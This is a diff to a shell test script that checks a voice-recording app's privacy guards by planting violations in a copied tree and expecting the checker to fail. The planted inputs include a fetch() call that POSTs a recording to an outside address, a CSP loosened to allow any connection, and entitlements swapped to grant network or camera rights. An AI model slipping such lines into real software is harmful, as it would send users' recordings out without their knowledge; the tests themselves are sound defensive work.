@@ -48,10 +48,11 @@ copy() {
   cp "$REPOSITORY_ROOT"/web/ramble/*.* "$tree/web/ramble/"
   mkdir -p "$tree/web/voices/mac"
   cp -R "$REPOSITORY_ROOT/web/voices/game" "$tree/web/voices/game"
+  cp -R "$REPOSITORY_ROOT/web/voices/whisper" "$tree/web/voices/whisper"
   cp "$REPOSITORY_ROOT"/web/voices/*.* "$tree/web/voices/"
   cp "$REPOSITORY_ROOT/web/voices/mac/voices.py" "$tree/web/voices/mac/"
   mkdir -p "$tree/apps/voices-mac"
-  cp -R "$REPOSITORY_ROOT/apps/voices-mac/Sources" "$REPOSITORY_ROOT/apps/voices-mac/Voices.entitlements" "$tree/apps/voices-mac/"
+  cp -R "$REPOSITORY_ROOT/apps/voices-mac/Sources" "$REPOSITORY_ROOT"/apps/voices-mac/*.entitlements "$REPOSITORY_ROOT/apps/voices-mac/Info.plist" "$REPOSITORY_ROOT"/apps/voices-mac/*.lproj "$tree/apps/voices-mac/"
   cp -R "$REPOSITORY_ROOT/apps/desktop/ui" "$tree/apps/desktop/ui"
   cp "$REPOSITORY_ROOT/apps/desktop/src-tauri/tauri.conf.json" "$tree/apps/desktop/src-tauri/"
   echo "$tree"
@@ -226,6 +227,14 @@ sed -i.bak "s#connect-src 'self'#connect-src *#" "$tree/web/voices/index.html"
 expect_fail "$tree" "a recording app that may connect to any address passed"
 
 tree=$(copy)
+echo 'await fetch("https://example.com/whisper", { method: "POST", body: sound });' >> "$tree/web/voices/whisper/round.js"
+expect_fail "$tree" "the whisper round sending a recording by itself passed"
+
+tree=$(copy)
+sed -i.bak "s#connect-src 'self'#connect-src *#" "$tree/web/voices/whisper/index.html"
+expect_fail "$tree" "a whisper round that may connect to any address passed"
+
+tree=$(copy)
 echo 'import urllib.request' >> "$tree/web/voices/mac/voices.py"
 expect_fail "$tree" "a tool on the Mac that can call out passed"
 
@@ -244,6 +253,10 @@ expect_fail "$tree" "the recording app's window following any link passed"
 tree=$(copy)
 sed -i.bak 's#com.apple.security.device.audio-input#com.apple.security.network.client#' "$tree/apps/voices-mac/Voices.entitlements"
 expect_fail "$tree" "the recording app with the right to use the network passed"
+
+tree=$(copy)
+cp "$tree/apps/voices-mac/Whisper.entitlements" "$tree/apps/voices-mac/Voices.entitlements"
+expect_fail "$tree" "the recording app that teaches with a right to the camera passed"
 
 tree=$(copy)
 expect_pass "$tree" "the clean tree fails with cargo available"
